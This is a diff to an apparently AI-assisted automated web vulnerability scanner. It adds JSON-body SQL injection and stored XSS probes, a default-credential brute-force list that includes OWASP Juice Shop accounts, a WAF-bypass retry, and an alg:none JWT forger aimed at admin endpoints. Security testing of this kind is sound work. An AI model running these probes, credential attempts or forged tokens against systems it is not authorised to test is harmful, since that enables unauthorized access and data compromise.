+                                await _emit_http_request(scan_id, "POST", path, resp.status_code, t_dur, "Injection", anomaly)
+
+                            test_results.append({
+                                "endpoint": path, "method": "POST (JSON)", "payload": payload,
+                                "status": resp.status_code, "body_snippet": body[:500],
+                                "content_type": resp.headers.get("content-type", ""),
+                                "fields_tested": field_set,
+                            })
+
+                            if any(ind in body for ind in sql_indicators):
+                                await state.add_vuln({
+                                    "vulnType": vuln_type,
+                                    "severity": "critical",
+                                    "endpoint": path,
+                                    "method": "POST",
+                                    "payload": f"{json.dumps(json_data)}",
+                                    "proof": f"HTTP {resp.status_code} — SQL error indicator in JSON API response",
+                                    "cwe": "CWE-89",
+                                }, email)
+                                break
+                        except Exception:
+                            continue
+
     # Claude AI analysis of all collected results
     await _claude_analyze(scan_id, "Injection", test_results, state, email)
 
@@ -1055,7 +1844,11 @@ async def _analyze_xss(attack_surface: AttackSurface, state: ScanState, scan_id:
                 await _emit_attempt(scan_id, path, "GET", "XSS", payload)
                 try:
                     t_start = time.time()
-                    resp = await client.get(full_url, params={"q": payload, "search": payload, "query": payload}, timeout=10)
+                    # Test multiple common param names
+                    xss_params = {"q": payload, "search": payload, "query": payload,
+                                  "input": payload, "name": payload, "comment": payload,
+                                  "message": payload, "text": payload, "value": payload}
+                    resp = await client.get(full_url, params=xss_params, timeout=10)
                     t_dur = (time.time() - t_start) * 1000
                     # WAF Bypass: retry on 403
                     if resp.status_code == 403:
@@ -1167,6 +1960,43 @@ async def _analyze_xss(attack_surface: AttackSurface, state: ScanState, scan_id:
                 except Exception:
                     continue
 
+        # Test API endpoints with XSS in JSON body (stored XSS via API)
+        api_endpoints = [ep for ep in attack_surface.endpoints
+                        if re.match(r'^/(api|rest|v\d+)/', ep.get("path", ""))]
+        for ep in api_endpoints[:15]:
+            path = ep.get("path", "/")
+            full_url = f"{target_url.rstrip('/')}{path}"
+            xss_payload = payloads[0]  # <script>alert(1)</script>
+
+            # Try POST with XSS in common fields
+            for field_name in ["comment", "review", "message", "feedback", "name", "body", "text"]:
+                try:
+                    resp = await client.post(full_url, json={field_name: xss_payload}, timeout=10)
+                    xss_tests_run += 1
+
+                    test_results.append({
+                        "endpoint": path, "method": "POST (JSON)", "payload": xss_payload,
+                        "status": resp.status_code,
+                        "body_snippet": resp.text[:500],
+                        "content_type": resp.headers.get("content-type", ""),
+                        "field": field_name,
+                        "payload_reflected": xss_payload in resp.text,
+                    })
+
+                    if xss_payload in resp.text:
+                        await state.add_vuln({
+                            "vulnType": "Stored XSS via API",
+                            "severity": "high",
+                            "endpoint": path,
+                            "method": "POST",
+                            "payload": f'{{"{ field_name}": "{xss_payload}"}}',
+                            "proof": f"XSS payload stored and reflected via API (HTTP {resp.status_code})",
+                            "cwe": "CWE-79",
+                        }, email)
+                        break
+                except Exception:
+                    continue
+
     # Claude AI analysis
     await _claude_analyze(scan_id, "XSS", test_results, state, email)
 
@@ -1185,12 +2015,19 @@ async def _analyze_auth(attack_surface: AttackSurface, state: ScanState, scan_id
             full_url = endpoint if endpoint.startswith("http") else f"{target_url.rstrip('/')}{endpoint}"
             fields = flow.get("fields", [])
 
-            # Test weak creds
+            # Test weak creds — common defaults + Juice Shop style
             weak_creds = [
                 {"email": "admin@admin.com", "password": "admin123"},
                 {"email": "admin", "password": "admin"},
                 {"email": "test@test.com", "password": "test"},
                 {"email": "admin@example.com", "password": "password"},
+                {"email": "admin@juice-sh.op", "password": "admin123"},
+                {"email": "admin@juice-sh.op", "password": "admin1"},
+                {"email": "jim@juice-sh.op", "password": "ncc-1701"},
+                {"email": "user@example.com", "password": "password123"},
+                {"email": "admin", "password": "admin123"},
+                {"email": "root", "password": "root"},
+                {"email": "administrator", "password": "administrator"},
             ]
 
             for creds in weak_creds:
@@ -1259,6 +2096,10 @@ async def _analyze_auth(attack_surface: AttackSurface, state: ScanState, scan_id
                             await _emit_agent_message(scan_id, "Auth Analyzer", "IDOR Analyzer",
                                 f"Weak creds found ({creds.get('email')}) — try privileged access with these credentials.",
                                 "finding")
+                            # Cross-agent delegation: tell Injection to test authenticated endpoints
+                            await state.delegate_task("Auth", "Injection",
+                                "Test SQL injection on authenticated endpoints using discovered credentials",
+                                {"credentials": creds, "endpoint": endpoint}, scan_id)
                             break
                 except Exception:
                     continue
@@ -1290,6 +2131,49 @@ async def _analyze_auth(attack_surface: AttackSurface, state: ScanState, scan_id
                     }, email)
             except Exception:
                 pass
+
+        # Test JWT algorithm confusion (alg:none bypass)
+        import base64 as _b64
+        def _forge_jwt(payload_dict):
+            h = _b64.urlsafe_b64encode(json.dumps({"alg": "none", "typ": "JWT"}).encode()).rstrip(b"=").decode()
+            p = _b64.urlsafe_b64encode(json.dumps(payload_dict).encode()).rstrip(b"=").decode()
+            return f"{h}.{p}."
+
+        admin_paths = [ep.get("path", "") for ep in attack_surface.endpoints
+                       if any(kw in ep.get("path", "").lower() for kw in ["admin", "panel", "dashboard", "management"])]
+        # Also try common admin paths
+        admin_paths += ["/administration", "/admin", "/api/admin", "/rest/admin"]
+
+        for admin_path in set(admin_paths):
+            fake_token = _forge_jwt({"sub": "admin@admin.com", "role": "admin", "iat": int(time.time())})
+            full_url = f"{target_url.rstrip('/')}{admin_path}"
+            await _emit_attempt(scan_id, admin_path, "GET", "JWT Bypass", "alg:none token")
+            try:
+                resp = await client.get(full_url, headers={"Authorization": f"Bearer {fake_token}"}, timeout=10)
+                test_results.append({
+                    "endpoint": admin_path, "method": "GET",
+                    "payload": f"JWT alg:none (Bearer {fake_token[:50]}...)",
+                    "status": resp.status_code,
+                    "body_snippet": resp.text[:500],
+                    "test_type": "jwt_bypass",
+                })
+                if resp.status_code == 200:
+                    try:
+                        data = resp.json()
+                        if data and isinstance(data, (dict, list)):
+                            await state.add_vuln({
+                                "vulnType": "JWT Algorithm Confusion",
+                                "severity": "critical",
+                                "endpoint": admin_path,
+                                "method": "GET",
+                                "payload": f"alg:none JWT token",
+                                "proof": f"Admin endpoint accessible with forged JWT (alg:none). HTTP {resp.status_code}",
+                                "cwe": "CWE-287",
+                            }, email)
+                    except Exception:
+                        pass
+            except Exception:
+                continue
 
     # Claude AI analysis
     await _claude_analyze(scan_id, "Auth", test_results, state, email)
